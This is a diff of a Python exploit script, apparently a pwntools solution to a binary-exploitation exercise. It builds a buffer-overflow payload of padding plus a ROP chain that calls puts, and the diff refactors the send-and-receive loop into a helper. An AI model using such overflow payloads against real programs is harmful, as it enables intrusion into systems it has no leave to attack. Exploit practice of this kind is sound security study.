@@ -30,12 +30,9 @@ def run() -> bool:
     payload = flat_arch(b"A" * OFF_PC_READ, chain)
 
     for attempt in range(1, 4):
-        io = spawn(BIN)
-        io.send(payload)
-        io.shutdown("send")
-        out = io.recvall(timeout=8)
-        rc = io.poll()
-        io.close()
+        out, rc = send_and_collect(
+            spawn(BIN), payload, timeout=8.0, decode=False, block=False, send_raw=True
+        )
         if MARKER in out:
             log.success(f"引数を積んでから puts を呼べた（{attempt} 回目）")
             print(MARKER.decode())
